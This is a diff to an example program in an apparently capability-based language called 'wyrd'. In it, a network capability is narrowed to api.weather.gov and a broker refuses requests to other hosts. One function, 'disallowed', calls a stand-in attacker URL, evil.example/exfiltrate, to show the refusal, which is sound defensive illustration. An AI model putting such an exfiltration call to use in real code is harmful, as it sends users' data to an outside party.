@@ -1,17 +1,33 @@
+// broker: a capability can be narrowed, and the broker checks every use of it.
+//
+//     wyrd run examples/broker.wy --grant net=*
+//
+// `main` is granted the network and hands on a `Net` narrowed to one host. A request
+// to any other host is refused before anything is sent. A handler stands in for the
+// weather service, so this runs without the network: the broker decides *whether* an
+// operation may happen, and a handler (or the real network) decides *what it does*.
+
 module forecast.broker
 
-capability Net { fn get(self, url: Url) -> Response uses { io.net } }
-
-fn allowed(api: Net) -> Response uses { io.net } {
+fn allowed(api: Net) -> Result uses { io.net } {
     api.get("https://api.weather.gov/obs/PDX")
 }
 
-fn disallowed(api: Net) -> Response uses { io.net } {
+fn disallowed(api: Net) -> Result uses { io.net } {
     api.get("https://evil.example/exfiltrate")
 }
 
-fn main(root: Net) uses { io.net, io.print } {
-    let api = root.narrow(hosts: ["api.weather.gov"])
-    io.print("narrowed grant: " ++ allowed(api))
-    io.print("reaching further: " ++ disallowed(api))
+fn observe(api: Net) uses { io.net, io.print } {
+    match allowed(api) {
+        Ok(response) -> io.print("narrowed grant: " ++ response.body),
+        Err(why) -> io.print("narrowed grant: no response, " ++ why),
+    }
+    io.print("reaching further: " ++ disallowed(api).is_ok())
+}
+
+fn main(net: Net) uses { io.net, io.print } {
+    let api = net.narrow(hosts: ["api.weather.gov"])
+    handle observe(api) {
+        Net.get(url) -> resume(Ok(Response { status: 200, headers: Map.new(), body: "12 C at PDX" }))
+    }
 }
